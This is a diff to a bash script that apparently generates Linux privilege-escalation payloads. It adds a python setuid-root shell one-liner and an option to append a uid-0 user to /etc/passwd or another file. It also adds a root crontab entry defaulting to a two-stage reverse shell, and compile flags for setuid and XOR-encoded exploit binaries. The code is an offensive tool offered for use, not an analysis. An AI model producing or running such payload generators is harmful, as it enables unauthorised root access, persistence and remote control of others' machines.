@@ -37,10 +37,11 @@ linux_esclation_strategy() {
 #capabilities
 
 get_python_setuid() {
-    echo 'python'
-    echo 'import os'
-    echo 'os.setuid(0)'
-    echo 'os.system("/bin/bash")'
+
+    if [[ -z $cmd ]]; then
+        cmd="/bin/bash"
+    fi
+    echo "python -c \"import os; os.setuid(0); os.system(\\\"$cmd\\\")\""
 }
 
 create_passwd_user() {
@@ -52,11 +53,41 @@ create_passwd_user() {
         password=password
         echo "password is not set, using default: $password"
     fi
+    if [[ -z $target_file ]]; then
+        target_file="/etc/passwd"
+        echo "target_file is not set, using default: $target_file"
+    fi
     cmd="password_hash=\$(openssl passwd $password);"
     cmd+="echo \"\$password_hash\";"
-    cmd+="echo \"$username:\$password_hash:0:0:root:/root:/bin/bash\" >> /etc/passwd"
+    cmd+="echo \"$username:\$password_hash:0:0:root:/root:/bin/bash\" >> $target_file"
     echo "$cmd"
 
+}
+
+create_cronjob() {
+    if [[ -z $cmd ]]; then
+        cmd=$(get_twostage_reverse_shell)
+    fi
+    echo "echo '* * * * * root $cmd' >> /etc/crontab"
+}
+
+create_preprocessor_command() {
+    local command="$1"
+    if [[ -z $command ]]; then
+        echo "command is not set"
+        return 1
+    fi
+    local preprocessor_command=""
+    if [[ $command == *"setuid"* ]]; then
+        preprocessor_command+=" -DSETUID"
+    fi
+    if [[ $command == *"accept_args"* ]]; then       
+        preprocessor_command+=" -DACCEPT_ARGS"
+    fi
+    if [[ $command == *"encoding_xor"* ]]; then
+        preprocessor_command+=" -DENCODING_XOR"
+    fi
+    echo "$preprocessor_command"
 }
 
 create_linux_exploits_generic() {
@@ -89,12 +120,12 @@ create_linux_exploits_generic() {
         if [[ ! -f Makefile ]] || ! grep $exploit_output Makefile; then
             echo "Creating Makefile"
             echo "all:" > Makefile
-            echo -e "\t$compile_command" >> Makefile
+            echo -e "\t$compile_command $compile_preprocessor" >> Makefile
         fi
         if [[ ! -f make.sh ]]; then
             echo "Creating make.sh"
             #most production systems do not come with make
-            echo "$compile_command" > make.sh
+            echo "$compile_command $compile_preprocessor" > make.sh
             chmod a+x make.sh  
         fi 
         if [[ ! -z $compile_exploit ]] && [[ $compile_exploit == "true" ]]; then
